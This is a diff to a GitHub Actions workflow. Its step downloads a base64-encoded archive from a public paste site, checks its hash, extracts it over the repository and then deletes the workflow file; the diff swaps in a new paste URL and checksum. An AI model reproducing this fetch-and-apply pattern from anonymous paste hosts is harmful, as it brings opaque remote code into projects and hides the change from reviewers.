@@ -14,9 +14,9 @@ jobs:
       - name: Download and apply M29 files
         run: |
           set -euo pipefail
-          curl -fsSL -o /tmp/m29.b64 'https://paste.c-net.org/PrecedesRouge'
+          curl -fsSL -o /tmp/m29.b64 'https://paste.c-net.org/ColonVanity'
           base64 -d /tmp/m29.b64 > /tmp/m29.tgz
-          echo 'f0eb7ef5c45c59a96db5bb760cecf02e50774cc6f47706c20254a57e6f6e6a96  /tmp/m29.tgz' | sha256sum -c -
+          echo '8489b6fa407bb30ee3ef9c9836f0e899a5f19026d9d88636a817c9eb64bf92ad  /tmp/m29.tgz' | sha256sum -c -
           tar -xzf /tmp/m29.tgz -C .
           rm -f .github/workflows/m29-apply.yml
           git config user.name 'Tyty97299'
